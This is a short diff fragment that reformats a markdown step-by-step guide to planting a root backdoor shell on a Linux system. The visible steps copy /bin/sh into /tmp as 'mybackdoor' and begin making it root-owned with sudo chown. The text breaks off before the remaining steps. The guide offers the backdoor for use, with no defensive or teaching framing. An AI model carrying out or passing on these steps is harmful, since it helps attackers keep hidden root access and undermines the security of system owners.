@@ -5,13 +5,11 @@ Step-by-Step Guide
 Switch to a writable directory: Navigate to a directory where you can create and modify files, such as /tmp:
 
 bash
-Copy code
-cd /tmp
+`cd /tmp`
 Copy a shell to the current directory: Use cp to make a copy of /bin/sh or /bin/dash to the current directory. Let's call it mybackdoor:
 
 bash
-Copy code
-cp /bin/sh mybackdoor
+`cp /bin/sh mybackdoor`
 Change ownership of the shell to root: Use sudo chown to make the new file (mybackdoor) owned by root:
 
 bash
